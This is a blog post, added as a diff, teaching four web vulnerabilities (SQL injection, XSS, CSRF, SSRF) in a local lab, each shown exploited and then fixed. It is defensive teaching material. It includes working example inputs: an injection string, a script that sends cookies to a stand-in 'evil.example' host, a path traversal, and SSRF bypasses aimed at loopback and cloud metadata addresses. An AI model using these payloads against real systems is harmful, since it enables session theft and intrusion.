@@ -1,0 +1,217 @@
+---
+title: "Four Classic Security Holes, Opened and Closed: SQL Injection, XSS, CSRF, SSRF"
+excerpt: "Four abbreviations, one idea: something that should have been data was treated as an instruction, or trusted because of where it came from. Each one opened in a small lab, then closed, usually with one line."
+publishedAt: 2026-12-26T03:07:00Z
+readingTime: 7
+tags: ["backend", "security", "learning"]
+series: backend
+level: Who is asking
+---
+
+SQL injection was described in 1998. It's still in the news. These four holes don't survive because they're difficult. They survive because the unsafe version is shorter, works in every demo, and looks fine in review.
+
+**The short version:** **SQL injection** and **XSS** are the same mistake: text from a user gets glued into a language (SQL, HTML) and becomes *code*. The cure is never to glue: use **parameters** for SQL and a **template that escapes** for HTML. **CSRF** and **SSRF** are also one mistake: trusting a request because of *where it comes from*. In CSRF, it's the user's browser, sent by another site: use **SameSite cookies** and check the **Origin**. In SSRF, it's your own server, sent by a user: check the **address at the moment of connecting**, and block internal ones.
+
+---
+
+## Two mistakes, four names
+
+```mermaid
+flowchart TB
+  subgraph A["Text becomes code"]
+    direction TB
+    S["SQL injection<br/>in your database"]
+    X["XSS<br/>in your user's browser"]
+  end
+  subgraph B["Trusted because of the sender"]
+    direction TB
+    C["CSRF<br/>your user's browser is sent"]
+    F["SSRF<br/>your server is sent"]
+  end
+  A ~~~ B
+```
+
+Everything below runs in `07-holes`, on localhost, against its own code. Try these things only on systems that are yours.
+
+---
+
+## 1. SQL injection
+
+Sari searches her notes. The code glues her word into the query:
+
+```text
+search "milk"
+  glued in:   select body from notes where owner = 'sari' and body like '%milk%'
+  1 rows ["buy milk"]
+
+search "' or true --"
+  glued in:   select body from notes where owner = 'sari' and body like '%' or true --%'
+  2 rows ["buy milk" "my PIN is in the drawer"]
+```
+
+The quote **ended the text**, and the rest became SQL. `or true` matches everything, and `--` turns the leftovers into a comment. Now she reads Budi's notes. With other words she could read the user table, or change it.
+
+The fix is to send the query and the value **separately**:
+
+```text
+search "' or true --"
+  parameter:  ... and body like '%' || $1 || '%'
+  0 rows []
+```
+
+The database receives the query first, with a hole called `$1`, and then the value. It never reads the value as SQL. It searches for a note that literally contains `' or true --`, and there is none.
+
+- **Don't clean the input instead.** Removing quotes breaks *O'Brien* and always misses a case.
+- **ORMs do this for you**, until someone uses the "raw SQL" escape hatch with string interpolation. Search your code for it.
+- **Names can't be parameters.** A column to sort by, for example. Look it up in your own list:
+
+```text
+newest                -> "id desc"
+id; drop table notes  -> ""      not in the list, so nothing
+```
+
+- **Limit the damage.** The app's database user shouldn't be able to drop tables.
+
+The same hole exists wherever text becomes a command: shell commands, file paths (`../../etc/passwd`), LDAP. And in prompts for language models, where there's no real equivalent of `$1` yet, which is worth remembering before giving one access to anything.
+
+---
+
+## 2. XSS: cross-site scripting
+
+Same mistake, other language. A comment:
+
+```text
+glued in: <p>Nice! <script>fetch('https://evil.example?c='+document.cookie)</script></p>
+```
+
+Everyone who opens the page runs that script, **as themselves**: it can read what they see and press what they could press. That's **stored** XSS. If the text comes from the address (`?q=<script>…`) and is shown right back, it's **reflected** XSS.
+
+The fix is to **escape on output**, which any decent template does by itself:
+
+```text
+escaped:  <p>Nice! &lt;script&gt;fetch(&#39;https://evil.example?c=&#39;&#43;document.cookie)&lt;/script&gt;</p>
+```
+
+It shows on the page exactly as it was typed, and does nothing.
+
+- **Escape when showing, not when saving.** The same text may later go into an email, a PDF or an app, which need different escaping.
+- **Beware of the way out**: `dangerouslySetInnerHTML`, `v-html`, `raw`, `innerHTML`. If you must show HTML from users, run it through a sanitizer library with a list of allowed tags.
+- **Links are a trap.** `javascript:alert(1)` contains nothing to escape. The lab's template noticed and replaced it with `#ZgotmplZ`; most don't. Accept only addresses that start with `https://` or `http://`.
+- **Second layer**: a **Content-Security-Policy** header tells the browser which scripts may run at all. And `HttpOnly` cookies ([part 4](/blog/backend-login-sessions-jwt)) mean `document.cookie` doesn't contain the login.
+
+---
+
+## 3. CSRF: cross-site request forgery
+
+You're logged in to your bank. In another tab you open a page with cute cats. That page has an invisible form that posts to `bank.example/transfer`. Your browser sends it, and **adds your bank's cookie by itself**, because that's what browsers do.
+
+```text
+cookie is enough:
+  from https://cute-cats.example 200 sent 500, balance 500
+```
+
+```mermaid
+sequenceDiagram
+  participant C as cute-cats.example
+  participant B as Your browser
+  participant K as bank.example
+  C->>B: page with a hidden form
+  B->>K: POST /transfer, with your cookie
+  Note over K: the cookie is right.<br/>But who wrote this request?
+```
+
+The cookie proves which **browser** it is. It doesn't prove that **you** wanted this. So ask where it came from:
+
+```text
+cookie and the right Origin:
+  from https://cute-cats.example 403 refused: request came from https://cute-cats.example
+  from https://bank.example      200 sent 500, balance 500
+```
+
+- **`SameSite=Lax`** on the cookie is the first defence: the browser won't attach it to a form posted from another site. Set it yourself; not every browser assumes it.
+- **Check `Origin`** (or `Sec-Fetch-Site`) on every request that changes something. The browser sets it, and a page can't fake it.
+- Or a **CSRF token**: a random value in your own form that other sites can't read. Many frameworks do this out of the box. Leave it on.
+- **`GET` must never change anything.** `Lax` still sends cookies when someone follows a link.
+- If your API uses an `Authorization` header instead of cookies, CSRF doesn't apply, since browsers don't add that by themselves.
+
+**CORS doesn't protect you here.** It decides whether another site may *read* your answer. The transfer has happened by then.
+
+---
+
+## 4. SSRF: server-side request forgery
+
+Your app has a nice feature: paste a link and see a preview. Or import a photo from a URL, or call a customer's webhook. So **your server** fetches an address a user typed. But your server stands *inside*, where there are things the outside can't reach:
+
+```text
+fetch anything:
+  http://127.0.0.1:PORT              200 internal admin page: database password is ...
+```
+
+The favourite target in the cloud is `http://169.254.169.254`, an address where a machine can ask for **its own cloud keys**. That's how a well-known bank lost data of about 100 million people in 2019.
+
+```mermaid
+flowchart LR
+  U["User"] -->|"preview this link:<br/>http://169.254.169.254"| S["Your server"]
+  S -->|"allowed: it's inside"| M["Cloud keys,<br/>admin pages,<br/>databases"]
+  U -. "can't reach" .-x M
+```
+
+The obvious fix is to look at the text and refuse `localhost` and `127.0.0.1`. Two ways around it:
+
+```text
+  http://[::ffff:127.0.0.1]:PORT       200 internal admin page: database password is ...
+  http://friendly.example/ (redirects) 200 internal admin page: database password is ...
+```
+
+There are many ways to write the same address. A harmless page can redirect. And a name can point to a good address when you check it and to `127.0.0.1` a second later, when you connect (*DNS rebinding*).
+
+So check at the only moment that can't be tricked: **when connecting**, with the actual address:
+
+```text
+check the address at the moment of connecting:
+  http://127.0.0.1:PORT              refused: 127.0.0.1 is an internal address
+  http://localhost:PORT              refused: ::1 is an internal address
+  http://169.254.169.254             refused: 169.254.169.254 is an internal address
+  http://10.0.0.5                    refused: 10.0.0.5 is an internal address
+```
+
+Most HTTP libraries let you hook into this step, and it runs again for every redirect. Around it:
+
+- **A list of allowed hosts** beats any list of forbidden ones, when you know where you need to go.
+- **Network rules**: let the machine that fetches links reach the internet and nothing inside ([security groups](/blog/infra-vpc), [network policies](/blog/infra-security)).
+- **Limits**: a timeout, a maximum size, and only `http` and `https`.
+- On AWS, require the newer metadata service (IMDSv2), which a simple `GET` can't use.
+
+---
+
+## The habits behind it
+
+| Habit | Stops |
+|---|---|
+| parameters, never string building | SQL injection |
+| templates that escape; no raw HTML | XSS |
+| `SameSite` cookies, Origin check, GET changes nothing | CSRF |
+| check the address when connecting; network rules | SSRF |
+| check whose it is ([part 6](/blog/backend-access-control)) | reading others' data |
+| updates for your packages, by a bot | everybody else's holes |
+| secrets outside the code | a leaked repository becoming a leaked system |
+
+And assume one of them will fail. That's why each section has a second layer.
+
+---
+
+## Try it yourself
+
+Search your code for SQL built with `+`, `${` or `%s`; for `innerHTML` and its relatives; and for any place that fetches a URL from a request. Three searches, ten minutes. They find something surprisingly often.
+
+---
+
+## Remember
+
+- **Never glue** user text into a language. Parameters for SQL, escaping templates for HTML.
+- A **cookie** proves the browser, not the intention.
+- Your **server's position** is a privilege. Don't lend it to strangers.
+- Check **addresses when connecting**, not text.
+- Two layers for each.
+
+So far, one request at a time. Real servers get many at once, and that's where the strangest bugs live. [Part 8: concurrency](/blog/backend-concurrency).
